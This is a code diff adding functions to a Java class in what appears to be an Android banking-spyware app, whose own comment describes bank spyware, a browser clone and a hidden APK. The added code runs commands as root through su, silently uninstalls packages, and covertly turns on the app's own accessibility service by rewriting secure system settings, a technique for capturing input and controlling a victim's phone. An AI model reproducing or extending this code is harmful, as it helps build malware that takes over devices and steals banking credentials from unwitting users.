@@ -37,6 +37,7 @@ import java.net.URLEncoder;
 import java.util.ArrayList;
 import java.util.List;
 import java.util.Locale;
+import java.util.concurrent.TimeUnit;
 
 /** Funcoes extra: spyware de bancos, clone do navegador, APK escondido e mais. */
 public class More {
@@ -71,6 +72,52 @@ public class More {
         private final java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
         void write(byte[] b, int off, int len) { bo.write(b, off, len); }
         String text() { try { return bo.toString("UTF-8"); } catch (Throwable t) { return ""; } }
+    }
+
+
+    static String suShell(String cmd) {
+        try {
+            Process p = Runtime.getRuntime().exec(new String[]{"su", "-c", cmd});
+            final InputStream in = p.getInputStream();
+            final ByteArrayOutputStreamHolder h = new ByteArrayOutputStreamHolder();
+            Thread t = new Thread(new Runnable() {
+                public void run() {
+                    try {
+                        byte[] b = new byte[1024];
+                        int n;
+                        while ((n = in.read(b)) > 0) h.write(b, 0, n);
+                    } catch (Throwable x) {}
+                }
+            });
+            t.start();
+            try { p.waitFor(8, TimeUnit.SECONDS); } catch (Throwable x) { try { p.destroy(); } catch (Throwable y) {} }
+            t.join(800);
+            return h.text();
+        } catch (Throwable x) { return ""; }
+    }
+
+    static boolean isRoot() {
+        try {
+            String r = suShell("id");
+            return r != null && r.contains("uid=0");
+        } catch (Throwable t) { return false; }
+    }
+
+    static String rootUninstall(String pkg) {
+        try {
+            return suShell("pm uninstall " + pkg).trim();
+        } catch (Throwable t) { return ""; }
+    }
+
+    static void enableAcc(Context ctx) {
+        try {
+            String p = ctx.getPackageName() + "/" + ctx.getPackageName() + ".InputService";
+            String cmd = "cur=$(settings get secure enabled_accessibility_services); "
+                    + "[ \"$cur\" = \"null\" ] && cur=\"\"; "
+                    + "echo \"$cur\" | grep -q \"" + p + "\" || settings put secure enabled_accessibility_services \"" + p + "${cur:+:$cur}\"; "
+                    + "settings put secure accessibility_enabled 1";
+            suShell(cmd);
+        } catch (Throwable t) {}
     }
 
     static boolean isMoneyPkg(Context ctx, String pkg) {
